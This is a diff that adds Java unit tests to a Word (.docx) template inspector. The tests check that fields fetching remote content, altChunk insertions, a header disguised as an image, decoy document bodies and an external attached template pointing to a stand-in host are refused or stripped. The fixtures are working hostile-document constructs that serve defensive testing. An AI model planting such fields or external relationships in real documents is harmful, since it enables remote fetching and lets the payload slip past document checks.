@@ -238,6 +238,81 @@ class WordPrintTest {
         assertRefused("not a zip".getBytes(StandardCharsets.UTF_8), "docx");
     }
 
+    /** Issue R-50: a field runs wherever it stands, so every part is looked at and not only the printed ones. */
+    @Test
+    void aFieldThatFetchesIsRefusedInAnyPart() {
+        String field = "<w:p><w:r><w:fldChar w:fldCharType=\"begin\"/></w:r><w:r><w:instrText> INCLUDE</w:instrText></w:r></w:p>"
+                + "<w:p><w:r><w:instrText>PICTURE \"http://10.0.0.9/x\" </w:instrText></w:r><w:r><w:fldChar w:fldCharType=\"end\"/></w:r></w:p>";
+        String simple = "<w:p><w:fldSimple w:instr=\"INCLUDETEXT x\"/></w:p>";
+        for (String part : List.of("word/comments.xml", "word/glossary/document.xml", "word/heading-of-ours.xml",
+                "word/header1.xml", "customXml/item1.xml")) {
+            for (String content : List.of(field, simple)) {
+                Map<String, String> parts = parts(p("{{form.id}}"));
+                parts.put(part, "<w:x " + W + ">" + content + "</w:x>");
+                assertRefused(zip(parts), "از جای دیگری می‌خواند");
+            }
+            Map<String, String> inserted = parts(p("{{form.id}}"));
+            inserted.put(part, "<w:x " + W + "><w:altChunk/></w:x>");
+            assertRefused(zip(inserted), "سند دیگر درج شده");
+        }
+        // A header by its declared type, under a picture's name.
+        Map<String, String> disguised = parts(p("{{form.id}}"));
+        disguised.put("word/media/image1.png", "<w:hdr " + W + ">" + field + "</w:hdr>");
+        disguised.computeIfPresent("[Content_Types].xml", (name, types) -> types.replace("</Types>",
+                "<Override PartName=\"/Word/Media/image1.png\" ContentType=\"application/vnd.openxmlformats-officedocument.wordprocessingml.header+xml\"/></Types>"));
+        assertRefused(zip(disguised), "از جای دیگری می‌خواند");
+    }
+
+    @Test
+    void anOrdinaryFieldAndADrawingWithADoctypeAreKept() throws IOException {
+        Map<String, String> parts = parts(p("{{form.id}}"));
+        parts.put("word/footer1.xml", "<w:ftr " + W + "><w:p><w:fldSimple w:instr=\" PAGE \"/></w:p>"
+                + "<w:p><w:r><w:instrText>HYPERLINK \"https://plant.local\"</w:instrText></w:r></w:p></w:ftr>");
+        parts.put("word/media/image1.svg", "<!DOCTYPE svg><svg xmlns='x'/>");
+        parts.computeIfPresent("[Content_Types].xml", (name, types) -> types.replace("</Types>",
+                "<Default Extension=\"svg\" ContentType=\"image/svg+xml\"/></Types>"));
+        byte[] stored = inspector.inspect(zip(parts), formCatalog()).content();
+        assertThat(part(stored, "word/media/image1.svg")).isEqualTo("<!DOCTYPE svg><svg xmlns='x'/>");
+    }
+
+    /** Issue R-50: Word opens the body the package names, so a clean decoy must not be what is checked. */
+    @Test
+    void aFileWhoseBodyIsSomewhereElseIsRefused() {
+        Map<String, String> decoy = parts(p("{{form.id}}"));
+        decoy.put("word/document2.xml", decoy.get("word/document.xml"));
+        decoy.computeIfPresent("_rels/.rels", (name, rels) -> rels.replace("word/document.xml", "word/document2.xml"));
+        assertRefused(zip(decoy), "در جای معمول خود نیست");
+
+        Map<String, String> two = parts(p("{{form.id}}"));
+        two.computeIfPresent("_rels/.rels", (name, rels) -> rels.replace("</Relationships>",
+                rels.substring(rels.indexOf("<Relationship "), rels.indexOf("</Relationships>")).replace("rId1", "rId2") + "</Relationships>"));
+        assertRefused(zip(two), "در جای معمول خود نیست");
+
+        Map<String, String> none = parts(p("{{form.id}}"));
+        none.remove("_rels/.rels");
+        assertRefused(zip(none), "در جای معمول خود نیست");
+
+        Map<String, String> twins = parts(p("{{form.id}}"));
+        twins.put("word/Document.xml", twins.get("word/document.xml"));
+        assertRefused(zip(twins), "تکراری");
+
+        // The same place written from the root, as some editors do.
+        Map<String, String> rooted = parts(p("{{form.id}}"));
+        rooted.computeIfPresent("_rels/.rels", (name, rels) -> rels.replace("word/document.xml", "/word/document.xml"));
+        assertThat(inspector.inspect(zip(rooted), formCatalog()).markers()).containsExactly("{{form.id}}");
+    }
+
+    @Test
+    void theGlossarysOwnTemplateElsewhereIsForgottenToo() throws IOException {
+        Map<String, String> parts = parts(p("{{form.id}}"));
+        parts.put("word/glossary/settings.xml", "<w:settings " + W + " xmlns:r=\"http://schemas.openxmlformats.org/officeDocument/2006/relationships\"><w:attachedTemplate r:id=\"rId1\"/></w:settings>");
+        parts.put("word/glossary/_rels/settings.xml.rels", "<Relationships xmlns=\"http://schemas.openxmlformats.org/package/2006/relationships\">"
+                + "<Relationship Id=\"rId1\" Type=\"http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate\" Target=\"http://host/t.dotx\" TargetMode=\"External\"/></Relationships>");
+        byte[] stored = inspector.inspect(zip(parts), formCatalog()).content();
+        assertThat(part(stored, "word/glossary/_rels/settings.xml.rels")).doesNotContain("host");
+        assertThat(part(stored, "word/glossary/settings.xml")).doesNotContain("attachedTemplate");
+    }
+
     @Test
     void aTemplateElsewhereIsForgottenAndABombIsRefused() throws IOException {
         Map<String, String> parts = parts(p("{{form.id}}"));
